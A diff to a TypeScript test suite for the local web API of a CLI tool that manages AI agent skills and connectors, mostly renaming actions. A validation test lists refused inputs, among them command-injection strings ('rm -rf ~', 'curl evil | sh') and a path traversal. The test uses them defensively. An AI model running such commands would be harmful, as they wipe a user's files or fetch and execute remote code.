@@ -75,7 +75,7 @@ test("a request with another Host is refused (DNS rebinding)", async () => {
 test("the API refuses calls without the launch token", async () => {
   assert.equal((await call("/api/state", { token: null })).status, 403);
   assert.equal((await call("/api/state", { token: "x".repeat(ui.token.length) })).status, 403);
-  const r = await call("/api/action", { method: "POST", token: null, body: { action: "connect", name: "themespace" } });
+  const r = await call("/api/action", { method: "POST", token: null, body: { action: "connector-on", name: "themespace" } });
   assert.equal(r.status, 403);
 });
 
@@ -101,18 +101,18 @@ test("status ships rulesOk, profileRules, layer tokens and display paths", async
   mkdirSync(join(HOME, ".claude", "skills", "old-notes"), { recursive: true });
   writeFileSync(join(HOME, ".claude", "skills", "old-notes", "SKILL.md"), "---\nname: old-notes\ndescription: Notes nobody reads.\n---\n");
   const id = JSON.parse(await hs("skills", "--json")).find((r: { name: string }) => r.name === "old-notes").id;
-  await hs("delete", id, "--yes");
+  await hs("remove", id, "--yes");
 
   const s = JSON.parse((await call("/api/state")).body);
-  for (const a of s.agents) assert.equal(a.rulesOk, a.rules === null ? null : a.rules === "wired" || a.rules === "project-level", a.name);
+  for (const a of s.agents) assert.equal(a.rulesOk, a.rules === null ? null : a.rules === "setUp" || a.rules === "projectLevel", a.name);
   const profile = new RegExp(s.profileRules.name);
   assert.ok(profile.test("my-setup") && !profile.test("Bad Name"), "the profile-name rule is the CLI's pattern");
   assert.ok(s.layers.length > 0);
   for (const l of s.layers) assert.equal(l.tokens, Math.round(l.bytes / 4), l.label);
   assert.deepEqual(s.projects, [project]);
   assert.deepEqual(s.projectsDisplay, ["~/work/site"]);
-  assert.equal(s.deleted.length, 1);
-  assert.equal(s.deleted[0].originDisplay, "~/.claude/skills/old-notes");
+  assert.equal(s.removed.length, 1);
+  assert.equal(s.removed[0].originDisplay, "~/.claude/skills/old-notes");
 });
 
 test("actions accept only known actions and manifest names", async () => {
@@ -120,9 +120,9 @@ test("actions accept only known actions and manifest names", async () => {
     { action: "update", name: null },
     { action: "enable", name: "academic" }, // the bundle model's actions are gone
     { action: "disable", name: "academic" },
-    { action: "connect", name: "../../etc" },
-    { action: "connect", name: "themespace; rm -rf ~" },
-    { action: "connect", name: "coding" }, // a category is not a connector
+    { action: "connector-on", name: "../../etc" },
+    { action: "connector-on", name: "themespace; rm -rf ~" },
+    { action: "connector-on", name: "coding" }, // a category is not a connector
     { action: "constructor", name: "coding" }, // inherited keys are not actions
     { action: "agent-install", name: "grok" }, // listed, but no official installer to run
     { action: "agent-install", name: "claude; curl evil | sh" },
@@ -145,16 +145,16 @@ test("actions accept only known actions and manifest names", async () => {
   for (const body of bad) assert.equal((await call("/api/action", { method: "POST", body })).status, 400, JSON.stringify(body));
 });
 
-test("connecting and disconnecting a connector runs the CLI and streams its result", async () => {
+test("turning a connector on and off runs the CLI and streams its result", async () => {
   // themespace is manual-only, so this never reaches npx.
-  const on = await call("/api/action", { method: "POST", body: { action: "connect", name: "themespace" } });
+  const on = await call("/api/action", { method: "POST", body: { action: "connector-on", name: "themespace" } });
   assert.equal(on.status, 200);
   const lines = on.body.trim().split("\n").map((l) => JSON.parse(l));
-  assert.equal(lines[0].command, "hashstack connect themespace --yes");
+  assert.equal(lines[0].command, "hashstack connector on themespace --yes");
   assert.equal(lines.at(-1).exit, 0);
   assert.ok(config().connected.includes("themespace"));
 
-  const off = await call("/api/action", { method: "POST", body: { action: "disconnect", name: "themespace" } });
+  const off = await call("/api/action", { method: "POST", body: { action: "connector-off", name: "themespace" } });
   assert.equal(JSON.parse(off.body.trim().split("\n").at(-1)!).exit, 0);
   assert.ok(!config().connected.includes("themespace"));
 });
@@ -166,7 +166,7 @@ test("a stack change is previewed by the CLI without saving, then runs as one co
   assert.deepEqual(p.ops.map((o: { op: string }) => o.op), ["install", "install"]);
   assert.match(p.lines[0], /^install {2}frontend-design from anthropics\/skills@/);
   assert.deepEqual(config().categories, {}, "a preview saves nothing");
-  assert.equal((await call("/api/preview", { method: "POST", body: { action: "rewire" } })).status, 400, "only stack changes preview");
+  assert.equal((await call("/api/preview", { method: "POST", body: { action: "rules-refresh" } })).status, 400, "only stack changes preview");
   assert.equal((await call("/api/preview", { method: "POST", body: { action: "stack-set", category: "nope", preset: "off" } })).status, 400);
 
   // Off has nothing to install, so this never reaches npx.
